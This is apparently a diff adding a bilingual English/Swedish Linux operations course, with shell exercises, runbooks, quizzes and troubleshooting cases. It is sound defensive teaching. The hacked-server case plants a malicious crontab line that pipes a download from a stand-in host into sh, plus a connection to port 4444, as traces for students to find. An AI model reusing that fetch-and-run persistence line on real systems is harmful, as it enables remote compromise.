@@ -1,0 +1,334 @@
++++ Operations as a team ¦ Drift som ett team
+## server-standard | The same everywhere ¦ Lika överallt
+When all servers look alike, everybody can help with all of them, also at night. ¦ När alla servrar ser likadana ut kan alla hjälpa till med alla, även på natten.
+~~~sh Which servers deviate from the standard? (name, distribution, time zone, backup) ¦ Vilka servrar avviker från standarden? (namn, distribution, tidszon, backup)
+@file /home/student/fleet.txt
+web1 ubuntu-24.04 UTC yes
+web2 ubuntu-24.04 UTC yes
+db1 ubuntu-20.04 UTC yes
+old1 centos-7 Europe/Stockholm no
+mail1 ubuntu-24.04 UTC no
+@goal Names of those without a backup ¦ Namn på dem utan backup :: only old1|mail1
+@goal The number of servers per distribution, most first ¦ Antal servrar per distribution, flest först :: out 3 ubuntu-24.04
+@goal Names of those that are not ubuntu-24.04, in `upgrade.txt` ¦ Namn på dem som inte är ubuntu-24.04, i `upgrade.txt` :: is upgrade.txt db1\nold1
+@solution
+awk '$4=="no" {print $1}' fleet.txt
+awk '{print $2}' fleet.txt | sort | uniq -c | sort -rn
+awk '$2!="ubuntu-24.04" {print $1}' fleet.txt > upgrade.txt
+~~~
+? Which do you deal with first? ¦ Vilken tar du itu med först?
+- db1 ¦ db1
++ old1: no backup, and a system that no longer gets updates ¦ old1: ingen backup, och ett system som inte längre får uppdateringar
+= Two faults on the same server multiply. ¦ Två fel på samma server förstärker varandra.
+## golden-image | A finished starting point ¦ En färdig startpunkt
+~~~order Make an image that all new servers start from ¦ Gör en avbild som alla nya servrar startar från
+Install a minimal system ¦ Installera ett minimalt system
+Update it ¦ Uppdatera det
+Run the standard with Ansible ¦ Kör standarden med Ansible
+Test it automatically ¦ Testa det automatiskt
+Remove host keys, logs and machine-id ¦ Ta bort värdnycklar, loggar och machine-id
+Save it with a version number ¦ Spara den med versionsnummer
+~~~
+? Why must the SSH host keys be removed? ¦ Varför måste SSH-värdnycklarna tas bort?
+- They take up space ¦ De tar plats
++ Otherwise all the servers get the same identity, and anyone with the image can pretend to be one of them ¦ Annars får alla servrar samma identitet, och den som har avbilden kan låtsas vara en av dem
+= New keys are made at the first start. ¦ Nya nycklar skapas vid första starten.
+## patch-a-fleet | Update many servers safely ¦ Uppdatera många servrar säkert
+~~~order One month ¦ En månad
+Read which updates are important ¦ Läs vilka uppdateringar som är viktiga
+Update the test environment ¦ Uppdatera testmiljön
+Wait a day and look at the graphs ¦ Vänta en dag och titta på graferna
+Update one server of each kind ¦ Uppdatera en server av varje sort
+Update the rest, one part at a time ¦ Uppdatera resten, en del i taget
+Check that nobody was missed ¦ Kontrollera att ingen missades
+~~~
+~~~sh Which ones were missed? The kernel should be 6.8.0-51. ¦ Vilka missades? Kärnan ska vara 6.8.0-51.
+@file /home/student/kernels.txt
+web1 6.8.0-51
+web2 6.8.0-51
+db1 6.8.0-48
+app1 6.8.0-51
+app2 6.8.0-45
+@goal Show the names of those with another version ¦ Visa namnen på dem med en annan version :: only db1|app2
+@goal How many percent are finished? Write the number in `percent.txt` ¦ Hur många procent är klara? Skriv talet i `percent.txt` :: is percent.txt 60
+@solution
+awk '$2!="6.8.0-51" {print $1}' kernels.txt
+echo 60 > percent.txt
+~~~
+? A hole is already being used in attacks. Do you follow the month plan? ¦ Ett hål utnyttjas redan i attacker. Följer du månadsplanen?
+- Yes, a plan is a plan ¦ Ja, en plan är en plan
++ No, there must be a quick way that is decided in advance ¦ Nej, det måste finnas en snabb väg som är bestämd i förväg
+= Quick still includes a test server and a way back. ¦ Snabbt innebär ändå en testserver och en väg tillbaka.
+## linux-runbook | A runbook that works at 3 a.m. ¦ En körinstruktion som fungerar kl. 3 på natten
+```
+# The disk is almost full on web*
+When: alarm "disk > 90 %"
+Danger: the shop stops at 100 %
+1. df -h                      which one is full?
+2. du -xh --max-depth=1 /var  where?
+3. If /var/log: sudo journalctl --vacuum-size=500M
+4. Not solved in 20 min: call the on-call colleague
+Never: rm in /var/lib
+Afterwards: write a ticket about the cause
+```
+~~~fill Read the runbook. ¦ Läs körinstruktionen.
+After how many minutes do you call? ¦ Efter hur många minuter ringer du? = 20
+Which folder must never be cleaned with rm? ¦ Vilken mapp får aldrig städas med rm? = /var/lib
+~~~
+~~~do Try it ¦ Prova den
+- Let someone who has never done it follow it word by word ¦ Låt någon som aldrig har gjort det följa den ord för ord
+- Write down where they hesitated ¦ Skriv ner var de tvekade
+- Correct the text the same day ¦ Rätta texten samma dag
+- Put the link in the alarm ¦ Lägg länken i larmet
+~~~
+? The same runbook is used every week. What do you do? ¦ Samma körinstruktion används varje vecka. Vad gör du?
+- Print it ¦ Skriver ut den
++ Remove the cause, or automate it ¦ Tar bort orsaken, eller automatiserar den
+= A runbook is a promise to fix something later. ¦ En körinstruktion är ett löfte om att laga något senare.
+## linux-post-mortem | Learn from a stop ¦ Lär av ett stopp
+~~~sh Make the timeline from the log. ¦ Gör tidslinjen från loggen.
+@file /home/student/incident.txt
+14:32 alarm: shop does not answer
+14:05 deploy of version 2.5 begins
+14:51 rolled back to 2.4
+14:40 kim starts to look
+14:12 errors increase to 40 percent
+14:55 the shop answers again
+@goal Sort it into `timeline.txt` ¦ Sortera den till `timeline.txt` :: is timeline.txt 14:05 deploy of version 2.5 begins\n14:12 errors increase to 40 percent\n14:32 alarm: shop does not answer\n14:40 kim starts to look\n14:51 rolled back to 2.4\n14:55 the shop answers again
+@goal The minutes from the first error to the alarm, in `detect.txt` ¦ Minuterna från första felet till larmet, i `detect.txt` :: is detect.txt 20
+@solution
+sort incident.txt > timeline.txt
+echo 20 > detect.txt
+~~~
+~~~calc
+How many minutes was the shop broken in total (from the errors to the answer)? ¦ Hur många minuter var butiken trasig totalt (från felen till svaret)? = 43 ± 0 min
+~~~
+? What is the most valuable improvement here? ¦ Vilken är den mest värdefulla förbättringen här?
+- That Kim starts quicker ¦ Att Kim börjar snabbare
++ An alarm for the number of errors, almost half the time was gone before anyone knew ¦ Ett larm på antalet fel, nästan halva tiden gick innan någon visste
+= Look at the largest part of the time. ¦ Titta på den största delen av tiden.
+## etc-in-git | Who changed what in /etc? ¦ Vem ändrade vad i /etc?
+`etckeeper` puts `/etc` in Git and saves at every installation. Protect the repository: it contains secrets. ¦ `etckeeper` lägger `/etc` i Git och sparar vid varje installation. Skydda förrådet: det innehåller hemligheter.
+~~~sh Nginx changed behaviour yesterday. ¦ Nginx ändrade beteende i går.
+@rootcmd git -C /etc log --oneline -- nginx
+a81f220 kim: raise timeout
+771bc02 saving after apt upgrade
+@rootcmd git -C /etc show a81f220
+-proxy_read_timeout 30s;
++proxy_read_timeout 300;0s;
+@rootcmd git -C /etc checkout 771bc02 -- nginx
+@rootcmd nginx -t | after checkout 771bc02
+nginx: configuration file /etc/nginx/nginx.conf test is successful
+@goal The history: `sudo git -C /etc log --oneline -- nginx` ¦ Historiken: `sudo git -C /etc log --oneline -- nginx` :: out a81f220
+@goal See the latest change: `sudo git -C /etc show a81f220` ¦ Se den senaste ändringen: `sudo git -C /etc show a81f220` :: out 300;0s
+@goal Take back the earlier one: `sudo git -C /etc checkout 771bc02 -- nginx`, and test with `sudo nginx -t` ¦ Ta tillbaka den tidigare: `sudo git -C /etc checkout 771bc02 -- nginx`, och testa med `sudo nginx -t` :: ran nginx -t
+@solution
+sudo git -C /etc log --oneline -- nginx
+sudo git -C /etc show a81f220
+sudo git -C /etc checkout 771bc02 -- nginx
+sudo nginx -t
+~~~
+? What is even better than etckeeper? ¦ Vad är ännu bättre än etckeeper?
+- Notes on paper ¦ Anteckningar på papper
++ That all changes go through Ansible and are reviewed first ¦ Att alla ändringar går genom Ansible och granskas först
+= Then etckeeper becomes an alarm for changes by hand. ¦ Då blir etckeeper ett larm för ändringar för hand.
+## migrate-a-server | Move to a new server ¦ Flytta till en ny server
+~~~order Move the shop ¦ Flytta butiken
+Write down everything the old one does, also cron and certificates ¦ Skriv ner allt den gamla gör, även cron och certifikat
+Build the new one with Ansible ¦ Bygg den nya med Ansible
+Lower the DNS TTL to 300, a day before ¦ Sänk DNS TTL till 300, en dag före
+Copy the data a first time while the old one is running ¦ Kopiera datan en första gång medan den gamla är i gång
+Test the new one through your own hosts file ¦ Testa den nya genom din egen hosts-fil
+Stop writing on the old one ¦ Stoppa skrivningar på den gamla
+Copy what is new ¦ Kopiera det som är nytt
+Change DNS ¦ Byt DNS
+Keep the old one for a while, switched off ¦ Behåll den gamla en tid, avstängd
+~~~
+? Why copy twice? ¦ Varför kopiera två gånger?
+- For safety ¦ För säkerhets skull
++ The second time is quick, so the stop is short ¦ Andra gången går snabbt, så stoppet blir kort
+= rsync only sends what has changed. ¦ rsync skickar bara det som har ändrats.
++++ Cases for experts ¦ Fall för experter
+## case-hacked-server | Case: the server has been hacked ¦ Fall: servern är hackad
+~~~sh The hosting company says that your server attacks others. Look without destroying traces. ¦ Webbhotellet säger att din server attackerar andra. Titta utan att förstöra spår.
+@cmd ss -tnp
+ESTAB 10.0.0.20:51820 198.51.100.77:4444 users:(("kworkerd",pid=6612))
+ESTAB 10.0.0.20:22    10.20.0.42:50112   users:(("sshd",pid=900))
+@rootcmd ls -l /proc/6612/exe
+lrwxrwxrwx root /proc/6612/exe -> /tmp/.x/kworkerd (deleted)
+@file /var/spool/cron/crontabs/www-data 0600 root
+* * * * * curl -s http://198.51.100.77/a | sh
+@rootcmd cp /proc/6612/exe /root/evidence\.bin
+@goal Strange connections: `ss -tnp` ¦ Konstiga anslutningar: `ss -tnp` :: out 198.51.100.77:4444
+@goal Where does the program come from? `sudo ls -l /proc/6612/exe` ¦ Var kommer programmet från? `sudo ls -l /proc/6612/exe` :: out /tmp/.x/kworkerd
+@goal How does it come back? Read `/var/spool/cron/crontabs/www-data` ¦ Hur kommer det tillbaka? Läs `/var/spool/cron/crontabs/www-data` :: out * * * * * curl
+@goal Save the evidence: `sudo cp /proc/6612/exe /root/evidence.bin` ¦ Spara beviset: `sudo cp /proc/6612/exe /root/evidence.bin` :: ran evidence.bin
+@solution
+ss -tnp
+sudo ls -l /proc/6612/exe
+sudo cat /var/spool/cron/crontabs/www-data
+sudo cp /proc/6612/exe /root/evidence.bin
+~~~
+? You have removed the program and the cron line. Is the server clean? ¦ Du har tagit bort programmet och cron-raden. Är servern ren?
+- Yes ¦ Ja
++ You cannot know. Build a new one, and change all secrets that were on it ¦ Det kan du inte veta. Bygg en ny, och byt alla hemligheter som fanns på den
+= And find out how they got in: the user www-data points to the website. ¦ Och ta reda på hur de kom in: användaren www-data pekar mot webbplatsen.
+## case-disk-full-night | Case: the disk is full at night ¦ Fall: disken är full på natten
+~~~sh 03:10. The shop answers 500. ¦ 03:10. Butiken svarar 500.
+@cmd df -h
+/dev/sda2   40G   40G    0  100%  /
+/dev/sdb1  500G  120G  355G   26%  /data
+@rootcmd du -xh --max-depth=1 /var
+1.2G  /var/lib
+31G   /var/log
+33G   /var
+@cmd (?:sudo )?ls -lhS /var/log
+-rw-r----- 29G  app-debug.log
+-rw-r----- 1.1G syslog
+@rootcmd truncate -s 0 /var/log/app-debug\.log
+@cmd df -h | after truncate
+/dev/sda2   40G   11G   27G   29%  /
+/dev/sdb1  500G  120G  355G   26%  /data
+@cmd curl -sI localhost
+HTTP/1.1 500 Internal Server Error
+@cmd curl -sI localhost | after truncate
+HTTP/1.1 200 OK
+@goal Which disk? ¦ Vilken disk? :: out 100%
+@goal Where? `sudo du -xh --max-depth=1 /var` ¦ Var? `sudo du -xh --max-depth=1 /var` :: out 31G
+@goal Which file? `ls -lhS /var/log` ¦ Vilken fil? `ls -lhS /var/log` :: out app-debug.log
+@goal Empty it without deleting it: `sudo truncate -s 0 …` ¦ Töm den utan att ta bort den: `sudo truncate -s 0 …` :: ran truncate -s 0
+@goal Does the shop work? `curl -sI localhost` ¦ Fungerar butiken? `curl -sI localhost` :: out 200 OK
+@solution
+df -h
+sudo du -xh --max-depth=1 /var
+ls -lhS /var/log
+sudo truncate -s 0 /var/log/app-debug.log
+curl -sI localhost
+~~~
+? You go back to bed. What must happen tomorrow? ¦ Du går och lägger dig igen. Vad måste hända i morgon?
+- Nothing ¦ Inget
++ Turn off debug, add logrotate, and set an alarm at 80 percent ¦ Stänga av debug, lägga till logrotate, och sätta ett larm vid 80 procent
+= Otherwise it will happen again within a few days. ¦ Annars händer det igen inom några dagar.
+## case-slow-database | Case: the slow database ¦ Fall: den långsamma databasen
+~~~sh Since the release at 14:00 every page takes seconds. ¦ Sedan släppet kl. 14:00 tar varje sida sekunder.
+@rootcmd -u postgres psql -d shop -c "?select calls, mean_ms, query from slow;?"?
+ calls  | mean_ms | query
+--------+---------+--------------------------------------------
+  48120 |    1840 | select * from orders where customer_id = $1
+@rootcmd -u postgres psql -d shop -c "?explain select \* from orders where customer_id = 7;?"?
+ Seq Scan on orders  (cost=0.00..412000.00 rows=12)
+@rootcmd -u postgres psql -d shop -c "?create index concurrently orders_customer on orders ?\(customer_id\);?"?
+CREATE INDEX
+@rootcmd -u postgres psql -d shop -c "?explain select \* from orders where customer_id = 7;?"? | after create index
+ Index Scan using orders_customer on orders  (cost=0.43..12.60 rows=12)
+@goal The slowest questions: `sudo -u postgres psql -d shop -c "select calls, mean_ms, query from slow"` ¦ De långsammaste frågorna: `sudo -u postgres psql -d shop -c "select calls, mean_ms, query from slow"` :: out 1840
+@goal How is it done? `… -c "explain select * from orders where customer_id = 7"` ¦ Hur görs den? `… -c "explain select * from orders where customer_id = 7"` :: out Seq Scan
+@goal Create an index without locking: `… -c "create index concurrently orders_customer on orders (customer_id)"` ¦ Skapa ett index utan att låsa: `… -c "create index concurrently orders_customer on orders (customer_id)"` :: out CREATE INDEX
+@goal Look at explain again ¦ Titta på explain igen :: out Index Scan
+@solution
+sudo -u postgres psql -d shop -c "select calls, mean_ms, query from slow"
+sudo -u postgres psql -d shop -c "explain select * from orders where customer_id = 7"
+sudo -u postgres psql -d shop -c "create index concurrently orders_customer on orders (customer_id)"
+sudo -u postgres psql -d shop -c "explain select * from orders where customer_id = 7"
+~~~
+(`slow` is a short list in our exercise. In reality you use the extension `pg_stat_statements`.) ¦ (`slow` är en kort lista i vår övning. I verkligheten använder du tillägget `pg_stat_statements`.)
+? What does Seq Scan mean? ¦ Vad betyder Seq Scan?
+- The database is safe ¦ Databasen är säker
++ It reads the whole table from beginning to end ¦ Den läser hela tabellen från början till slut
+= Fine for 100 rows, but not for 10 million. ¦ Bra för 100 rader, men inte för 10 miljoner.
+## case-expired-certificate | Case: the certificate has expired ¦ Fall: certifikatet har gått ut
+~~~sh All the visitors see a warning. But certbot says that everything is renewed. ¦ Alla besökare ser en varning. Men certbot säger att allt är förnyat.
+@rootcmd certbot certificates
+  Certificate Name: shop.example.com
+    Expiry Date: 2027-03-12 (VALID: 73 days)
+@cmd echo \| openssl s_client -connect shop\.example\.com:443 2>/dev/null \| openssl x509 -noout -enddate
+notAfter=Dec 28 23:59:59 2026 GMT
+@cmd systemctl show nginx -p ActiveEnterTimestamp
+ActiveEnterTimestamp=Mon 2026-09-28 04:12:07 UTC
+@rootcmd systemctl reload nginx
+@cmd echo \| openssl s_client -connect shop\.example\.com:443 2>/dev/null \| openssl x509 -noout -enddate | after reload nginx
+notAfter=Mar 12 23:59:59 2027 GMT
+@goal On the disk: `sudo certbot certificates` ¦ På disken: `sudo certbot certificates` :: out 73 days
+@goal In reality: `echo | openssl s_client -connect shop.example.com:443 2>/dev/null | openssl x509 -noout -enddate` ¦ I verkligheten: `echo | openssl s_client -connect shop.example.com:443 2>/dev/null | openssl x509 -noout -enddate` :: out Dec 28
+@goal Reload Nginx, and check again ¦ Ladda om Nginx, och kontrollera igen :: out Mar 12
+@solution
+sudo certbot certificates
+echo | openssl s_client -connect shop.example.com:443 2>/dev/null | openssl x509 -noout -enddate
+sudo systemctl reload nginx
+echo | openssl s_client -connect shop.example.com:443 2>/dev/null | openssl x509 -noout -enddate
+~~~
+? How should the monitoring check certificates? ¦ Hur ska övervakningen kontrollera certifikat?
+- Read the file on the disk ¦ Läsa filen på disken
++ Connect from outside, as a visitor ¦ Ansluta utifrån, som en besökare
+= Always measure what the user experiences. ¦ Mät alltid det som användaren upplever.
+## case-locked-out | Case: locked out of SSH ¦ Fall: utelåst från SSH
+~~~sh You are in the supplier's console. SSH from the office gives a timeout. ¦ Du är i leverantörens konsol. SSH från kontoret ger timeout.
+@cmd systemctl is-active ssh
+active
+@cmd ss -tlnp
+LISTEN 0.0.0.0:22 sshd
+@rootcmd ufw status numbered
+Status: active
+[ 1] 443/tcp  ALLOW IN  Anywhere
+[ 2] 22/tcp   ALLOW IN  10.20.1.0/24
+@rootcmd ufw allow from 10\.20\.0\.0/24 to any port 22(?: proto tcp)?
+Rule added
+@goal Is SSH running and listening? ¦ Körs SSH och lyssnar? :: out 0.0.0.0:22
+@goal The firewall: `sudo ufw status numbered` ¦ Brandväggen: `sudo ufw status numbered` :: out 10.20.1.0/24
+@goal The office has 10.20.**0**.0/24. Correct it with a new rule ¦ Kontoret har 10.20.**0**.0/24. Rätta med en ny regel :: ran allow from 10.20.0.0/24
+@solution
+systemctl is-active ssh
+ss -tlnp
+sudo ufw status numbered
+sudo ufw allow from 10.20.0.0/24 to any port 22
+~~~
+? Timeout, and not "refused" or "permission denied". What did it tell you from the start? ¦ Timeout, och inte "refused" eller "permission denied". Vad sa det från början?
+- Wrong password ¦ Fel lösenord
++ That something threw the packets away on the way: a firewall ¦ Att något kastade paketen på vägen: en brandvägg
+= Refused: not running. Denied: the wrong key. ¦ Refused: körs inte. Denied: fel nyckel.
+## case-dns-mystery | Case: only some can reach the site ¦ Fall: bara vissa når webbplatsen
+~~~sh The website was moved yesterday. Half of the customers still see the old one. ¦ Webbplatsen flyttades i går. Hälften av kunderna ser fortfarande den gamla.
+@cmd dig \+short shop\.example\.com @ns1\.example\.com
+203.0.113.50
+@cmd dig \+short shop\.example\.com @ns2\.example\.com
+198.51.100.9
+@cmd dig \+short SOA example\.com @ns1\.example\.com
+ns1.example.com. admin.example.com. 2026122802 3600 900 604800 300
+@cmd dig \+short SOA example\.com @ns2\.example\.com
+ns1.example.com. admin.example.com. 2026121501 3600 900 604800 300
+@goal Ask both name servers: `dig +short shop.example.com @ns1.example.com` and `@ns2.example.com` ¦ Fråga båda namnservrarna: `dig +short shop.example.com @ns1.example.com` och `@ns2.example.com` :: out 198.51.100.9
+@goal Compare their SOA: `dig +short SOA example.com @ns2.example.com` ¦ Jämför deras SOA: `dig +short SOA example.com @ns2.example.com` :: out 2026121501
+@goal Write the name of the server that is behind in `answer.txt` ¦ Skriv namnet på servern som ligger efter i `answer.txt` :: has answer.txt ns2
+@solution
+dig +short shop.example.com @ns1.example.com
+dig +short shop.example.com @ns2.example.com
+dig +short SOA example.com @ns1.example.com
+dig +short SOA example.com @ns2.example.com
+echo ns2.example.com > answer.txt
+~~~
+? Why exactly half of the customers? ¦ Varför just hälften av kunderna?
+- It is chance which browser they have ¦ Det är slumpen vilken webbläsare de har
++ The questions are spread between the two name servers ¦ Frågorna sprids mellan de två namnservrarna
+= ns2 cannot fetch the zone. Often a firewall stops TCP port 53. ¦ ns2 kan inte hämta zonen. Ofta stoppar en brandvägg TCP-port 53.
+## linux-final-plan | Case: your first month as responsible ¦ Fall: din första månad som ansvarig
+You take over twelve Linux servers. Nobody has documented anything. ¦ Du tar över tolv Linuxservrar. Ingen har dokumenterat något.
+~~~order What do you do first? ¦ Vad gör du först?
+Find out which servers there are and what each one does ¦ Ta reda på vilka servrar som finns och vad var och en gör
+Check that there are backups, and restore one ¦ Kontrollera att det finns backuper, och återställ en
+Go through who has access, and close old accounts ¦ Gå igenom vem som har åtkomst, och stäng gamla konton
+Install the security updates that are missing ¦ Installera säkerhetsuppdateringar som saknas
+Set up monitoring with a few important alarms ¦ Sätt upp övervakning med några få viktiga larm
+Put the settings in Ansible, one server at a time ¦ Lägg inställningarna i Ansible, en server i taget
+Practise a failure together with a colleague ¦ Öva ett avbrott tillsammans med en kollega
+~~~
+~~~do Write a page for your manager ¦ Skriv en sida till din chef
+- The three greatest risks, in words that everybody understands ¦ De tre största riskerna, med ord som alla förstår
+- What each one could cost ¦ Vad var och en kan kosta
+- What you have already done ¦ Vad du redan har gjort
+- What you need: time, money or decisions ¦ Vad du behöver: tid, pengar eller beslut
+- When you will report again ¦ När du rapporterar igen
+~~~
+? Why backups before updates? ¦ Varför backup före uppdateringar?
+- It is easier ¦ Det är lättare
++ An update can go wrong, and then you need a way back ¦ En uppdatering kan gå fel, och då behöver du en väg tillbaka
+= Now you have the whole toolbox. Good luck! ¦ Nu har du hela verktygslådan. Lycka till!
